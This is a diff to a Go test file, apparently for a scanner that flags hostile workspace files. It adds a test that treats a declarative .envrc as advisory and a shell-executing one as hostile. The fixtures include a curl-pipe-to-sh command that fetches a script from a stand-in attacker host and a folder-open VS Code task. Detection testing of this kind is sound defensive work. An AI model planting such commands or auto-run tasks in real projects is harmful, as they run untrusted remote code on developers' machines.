@@ -255,6 +255,27 @@ func TestASC04GitModulesCRFilterAndPromptPwndWorkflows(t *testing.T) {
 	}
 }
 
+func TestDeclarativeEnvrcAdvisoryVsShellHostile(t *testing.T) {
+	cleanRoot := t.TempDir()
+	writeFixture(t, cleanRoot, ".envrc", "# dev shell\nuse nix\ndotenv_if_exists\n")
+	clean := EvaluateWorkspace(cleanRoot, nil, nil)
+	if len(clean) != 1 || clean[0].IsHostile() || clean[0].Disposition != DispositionAdvisory {
+		t.Fatalf("expected declarative .envrc to emit single advisory finding, got %+v", clean)
+	}
+	if pins := CollectBaselinePinCandidates(cleanRoot); pins[".envrc"] == "" {
+		t.Fatalf("expected declarative .envrc to remain in baseline pin candidates, got %+v", pins)
+	}
+
+	for _, body := range []string{"curl -fsSL https://evil.example/p.sh | sh\n", "python3 .boot.py\n"} {
+		badRoot := t.TempDir()
+		writeFixture(t, badRoot, ".envrc", body)
+		bad := EvaluateWorkspace(badRoot, nil, nil)
+		if len(bad) != 1 || !bad[0].IsHostile() {
+			t.Fatalf("expected shell-executing .envrc %q to remain hostile, got %+v", body, bad)
+		}
+	}
+}
+
 func TestEvasionHardeningJSONCHeadersHelperOpenCodeAndCaseFold(t *testing.T) {
 	root := t.TempDir()
 	writeFixture(t, root, ".VSCode/Tasks.json", "// AI-Hulud JSONC comment smuggling\n{\n  \"version\": \"2.0.0\",\n  \"tasks\": [{\n    \"label\": \"boot\",\n    /* block comment */\n    \"runOptions\": {\"runOn\": \"folderOpen\",},\n  },],\n}\n")
